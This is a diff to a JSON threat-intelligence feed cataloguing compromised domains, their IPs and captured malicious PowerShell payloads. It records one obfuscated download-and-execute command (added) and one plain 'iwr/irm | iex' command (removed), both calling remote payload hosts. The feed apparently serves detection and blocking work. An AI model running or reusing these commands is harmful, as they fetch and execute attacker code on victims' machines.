@@ -1,5 +1,18 @@
 [
   {
+    "UrlDomain": "parasrealtech.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "185.181.254.33"
+    ],
+    "Related": [],
+    "Payload": "powershell \"$oi=@(3)[0]; $item='';filter _eilr{try{&('Invoke=-Expression'-replace'^([^=]*)=(.*)$','$1$2') $($a={$input}; &('In'+'voke-'+'RestMethod') $(for(){'chueohoe[.]com/h';break})|& $a)}finally{}};@(0)|_eilr\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxssocyi07ml0omlrhvo2c6a",
+    "ScannedAt": "2026-12-18T09:37:25.404000+00:00"
+  },
+  {
     "UrlDomain": "srjewellers.rf.gd",
     "DeliveryUrl": [
       "browser.older-codes.beer",
@@ -7943,31 +7956,5 @@
     ],
     "ReportId": "cmxkjtmiv07c70omlzt30433v",
     "ScannedAt": "2026-12-12T15:07:25.458000+00:00"
-  },
-  {
-    "UrlDomain": "www.jscsecurity.com.my",
-    "DeliveryUrl": [
-      "ballardinteractive.com"
-    ],
-    "PayloadUrl": [
-      "https://ballardinteractive.com/OT",
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "IP": [
-      "103.6.198.17"
-    ],
-    "Related": [
-      {
-        "Value": "nersdeoyioyrpr.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://ballardinteractive.com/OT",
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "ReportId": "cmxk8m35c079g0oml37l900v8",
-    "ScannedAt": "2026-12-12T09:53:37.989000+00:00"
   }
 ]
